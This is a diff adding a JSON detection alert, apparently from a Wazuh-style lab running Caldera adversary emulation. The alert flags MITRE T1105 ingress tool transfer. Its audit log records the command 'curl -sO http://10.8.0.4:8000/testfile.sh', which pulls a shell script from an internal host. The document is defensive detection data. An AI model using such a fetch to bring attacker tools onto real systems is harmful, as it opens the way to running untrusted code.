@@ -1,0 +1,80 @@
+{
+  "timestamp": "2026-12-18T21:54:45.555+0000",
+  "rule": {
+    "level": 8,
+    "description": "Transfert d'outil : fichier téléchargé avec /usr/bin/curl",
+    "id": "100760",
+    "mitre": {
+      "id": [
+        "T1105"
+      ],
+      "tactic": [
+        "Command and Control"
+      ],
+      "technique": [
+        "Ingress Tool Transfer"
+      ]
+    },
+    "firedtimes": 1,
+    "mail": false,
+    "groups": [
+      "linux",
+      "audit",
+      "caldera_cti",
+      "command_and_control"
+    ]
+  },
+  "agent": {
+    "id": "003",
+    "name": "linux-ids",
+    "ip": "10.8.0.6"
+  },
+  "manager": {
+    "name": "e68e0c22a177"
+  },
+  "id": "1797630885.949367",
+  "full_log": "type=SYSCALL msg=audit(1797640120.120:120): arch=c000003e syscall=59 success=yes exit=0 a0=55d1 a1=55d2 a2=55d3 a3=0 items=2 ppid=4120 pid=5120 auid=1000 uid=1000 gid=1000 euid=1000 suid=1000 fsuid=1000 egid=1000 sgid=1000 fsgid=1000 tty=(none) ses=3 comm=\"curl\" exe=\"/usr/bin/curl\" subj=unconfined key=\"cti_exec\" type=EXECVE msg=audit(1797640120.120:120): argc=3 a0=\"curl\" a1=\"-sO\" a2=\"http://10.8.0.4:8000/testfile.sh\" type=CWD msg=audit(1797640120.120:120): cwd=\"/home/kali\" type=PATH msg=audit(1797640120.120:120): item=0 name=\"/usr/bin/curl\" inode=1234 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL cap_fp=0 cap_fi=0 cap_fe=0 cap_fver=0 cap_frootid=0 type=PROCTITLE msg=audit(1797640120.120:120): proctitle=6375726C002D734F00687474703A2F2F31302E382E302E343A383030302F7465737466696C652E7368",
+  "decoder": {
+    "parent": "auditd",
+    "name": "auditd"
+  },
+  "data": {
+    "audit": {
+      "type": "SYSCALL",
+      "id": "120",
+      "arch": "c000003e",
+      "syscall": "59",
+      "success": "yes",
+      "exit": "0",
+      "ppid": "4120",
+      "pid": "5120",
+      "auid": "1000",
+      "uid": "1000",
+      "gid": "1000",
+      "euid": "1000",
+      "suid": "1000",
+      "fsuid": "1000",
+      "egid": "1000",
+      "sgid": "1000",
+      "fsgid": "1000",
+      "tty": "(none)",
+      "session": "3",
+      "command": "curl",
+      "exe": "/usr/bin/curl",
+      "key": "cti_exec",
+      "execve": {
+        "argc": "3",
+        "a0": "curl",
+        "a1": "-sO",
+        "a2": "http://10.8.0.4:8000/testfile.sh"
+      },
+      "cwd": "/home/kali",
+      "file": {
+        "name": "/usr/bin/curl",
+        "inode": "1234",
+        "mode": "0100755"
+      }
+    }
+  },
+  "location": "/var/log/audit/audit.log"
+}
